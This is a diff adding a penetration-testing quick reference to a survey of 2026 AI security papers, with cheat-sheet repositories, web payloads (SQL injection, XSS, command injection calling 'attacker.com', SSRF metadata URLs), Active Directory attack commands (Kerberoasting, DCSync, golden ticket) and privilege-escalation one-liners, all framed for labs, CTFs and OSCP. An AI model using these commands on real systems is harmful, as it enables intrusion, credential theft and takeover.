@@ -306,3 +306,125 @@ According to the 2026 attack vector summary, the attack surface has shifted from
 1. **Coverage limitations**: The above list is compiled from search results and does not represent all 2026 AI security papers. The search results lack systematic coverage of top conference proceedings (such as IEEE S&P, USENIX Security, CCS, NDSS).
 2. **URL accessibility**: Some IEEE Xplore and ACM papers require institutional subscriptions to access full texts; arXiv and Zenodo links are open access.
 3. **Recommendation**: For more comprehensive coverage, monitor arXiv `cs.CR` and `cs.AI` daily updates, as well as the official proceedings pages of top security conferences.
+
+
+
+
+
+
+
+
+
+Cheat Code
+
+
+
+
+
+
+
+
+
+
+
+
+There is no single document called "2026 Latest Cheat Code." The actual situation is: ethical hacking quick reference materials are distributed across multiple GitHub repositories, each covering different levels (from Web to Active Directory, from privilege escalation to OSCP exam rules). Below is the core quick reference resource system available in 2026.
+
+### Most Highly Recognized Comprehensive Repositories
+
+| Repository | Content | Stars/Scale | URL |
+|---|---|---|---|
+| **swisskyrepo/PayloadsAllTheThings** | Payloads and bypass techniques for Web application security and Pentest/CTF | ~83,759 stars  | github.com/swisskyrepo/PayloadsAllTheThings |
+| **akthanon/cheat_sheets** | 48 self-contained cheat sheets, organized by RECON/INFRA/CREDS/PAYLOADS phases | 48 files  | github.com/akthanon/cheat_sheets |
+| **puzzithinker/cybersecurity_cheatsheets** | **2026 updated version**, covers Nuclei, Ligolo-ng, ffuf enhancements, Hashcat v7+ | Continuously updated  | github.com/puzzithinker/cybersecurity_cheatsheets |
+| **Ilias1988/Hacking-Cheatsheets** | 127 guides, 77 topic folders, supports 12 languages (including Simplified Chinese) | 755 stars  | github.com/Ilias1988/Hacking-Cheatsheets |
+| **coreb1t/awesome-pentest-cheat-sheets** | Pentesting cheat sheet collection | 3,753 stars  | github.com/coreb1t/awesome-pentest-cheat-sheets |
+
+### Web Application Attack Quick Reference (Most Frequently Used)
+
+| Vulnerability Type | Core Payload/Command | Source |
+|---|---|---|
+| **SQL Injection** | `' ORDER BY 1--` / `' UNION SELECT NULL,table_name,NULL FROM information_schema.tables--` / `' AND pg_sleep(5)--` |  |
+| **XSS** | `<script>alert(1)</script>` / `"><img src=x onerror=alert(1)>` |  |
+| **Command Injection** | `%0Awhoami` (newline is best) / `& nslookup attacker.com &` |  |
+| **SSRF** | `http://169.254.169.254/latest/meta-data/` (AWS) / `http://metadata.google.internal/` (GCP) |  |
+| **JWT Attacks** | `jwt_tool.py TOKEN -X a` (algorithm confusion) / `-X n` (none algorithm) / `hashcat -m 16500` |  |
+| **XXE** | `php://filter/convert.base64-encode/resource=index.php` |  |
+| **Directory Fuzzing** | `ffuf -u http://target/FUZZ -w wordlist.txt` / `gobuster dir` / `feroxbuster` |  |
+
+### Active Directory Attack Quick Reference
+
+**Core Toolchain**: BloodHound, Impacket, Mimikatz, CrackMapExec, Rubeus, PowerView 
+
+| Attack Technique | Key Command | Hashcat Mode |
+|---|---|---|
+| **Password Spraying** | `kerbrute passwordspray -d domain.local --dc 10.10.10.10 users.txt Password123` | —  |
+| **Kerberoasting** | `Rubeus.exe kerberoast /outfile:hashes.txt` | `-m 13100`  |
+| **AS-REP Roasting** | `Get-DomainUser -PreauthNotRequired` | `-m 18200`  |
+| **LLMNR/NBT-NS Poisoning** | `sudo responder -I eth0 -wPv` | `-m 5600`  |
+| **NTLM Relay** | `impacket-ntlmrelayx -tf relay.txt -smb2support` | —  |
+| **DCSync** | `dcsync /domain:domain.local /user:krbtgt` | —  |
+| **Golden Ticket** | `ticketer.py -nthash KRBTGT_HASH -domain-sid S-1-5-21-xxx` | —  |
+| **AD CS ESC1** | `certipy req -u user@domain.local -p password -ca CA-NAME -template VulnTemplate -upn administrator@domain.local` | —  |
+
+**Active Directory Port Quick Reference**: 53 (DNS), 88 (Kerberos), 389 (LDAP), 445 (SMB), 636 (LDAPS), 5985 (WinRM) 
+
+### Privilege Escalation Quick Reference
+
+**Linux Top 10 Enumeration Checks** :
+1. `sudo -l` — NOPASSWD/whitelisted commands
+2. `find / -perm -4000 2>/dev/null` — SUID binaries
+3. `crontab -l` / `/etc/crontab` — writable scheduled tasks
+4. `uname -a; cat /etc/os-release` → searchsploit
+5. `awk -F: '$3==0 {$1}' /etc/passwd` — other UID 0 users
+6. `echo $PATH` — writable PATH directories
+7. `getcap -r / 2>/dev/null` — capabilities
+8. `/etc/exports` — NFS no_root_squash
+9. `id` — docker group membership
+10. `find /etc/systemd -writable` — writable service units
+
+**Linux Exploit Examples**:
+- SUID: `pkexec` CVE-2021-4034, `sudo` CVE-2019-14287
+- Sudo wildcard: `sudo tar cf /dev/null --checkpoint=1 --checkpoint-action=exec="sh root.sh"`
+- cap_setuid: `python3 -c 'import os; os.setuid(0); os.system("/bin/sh")'`
+- Docker escape: `docker run -v /:/mnt --rm -it alpine chroot /mnt sh` 
+
+**Windows Top 10 Enumeration Checks** :
+1. `whoami /priv` — SeImpersonatePrivilege, etc.
+2. `whoami /groups`
+3. `sc queryex type= service state= all` — unquoted paths, writable service binaries
+4. Registry autologon, SAM backups
+5. Writable folders / AlwaysInstallElevated
+6. `cmdkey /list`, saved RDP credentials
+7. Kernel/software version → searchsploit
+8. Token impersonation (Potato family, PrintSpoofer)
+9. Backup files
+10. `icacls` weak service ACL
+
+**Windows Exploit Examples**:
+- SeImpersonate → Potato family (Juicy/Rogue/Sweet Potato), PrintSpoofer
+- AlwaysInstallElevated: `reg query "HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer" /v AlwaysInstallElevated` 
+
+### 2026 OSCP Exam Rule Changes (Important)
+
+According to the OffSec official guide checked in August 2026 :
+
+**Prohibited Tools**:
+- SQLmap / SQLninja and similar automated exploitation tools
+- IP / ARP / DNS / NBNS spoofing
+- Responder LLMNR/NBT-NS poisoning
+
+**Metasploit Restrictions**:
+- Auxiliary modules / exploit modules / payloads have usage limits
+- Once restricted functionality is used on Target A, it cannot be used on Target B
+- Metasploit **cannot be used for pivoting**
+
+**Allowed Tools**: Nmap/NSE, Nikto, Burp Free/Community, DirBuster, BloodHound Legacy/CE, SharpHound, PowerView, Rubeus, evil-winrm, Mimikatz, Impacket, PrintSpoofer 
+
+**2026 Pivoting Trend**: Ligolo-ng (TUN-based transparent networking) is now recommended to replace or be used alongside older tools like chisel 
+
+### Key Reminders
+
+1. **"ALL" does not exist**: The above is a compilation of core resources, not an exhaustive list. The `#cheatsheet` tag on GitHub has 83 repositories, totaling 681,931 stars .
+2. **Compliance boundary**: All tools and payloads are only for **your own systems, isolated labs, CTFs, or environments with written authorization** .
+3. **Dynamic updates**: It is recommended to follow `puzzithinker/cybersecurity_cheatsheets` (2026 updated version) and `swisskyrepo/PayloadsAllTheThings` (highest star count, continuously maintained) for the latest content.
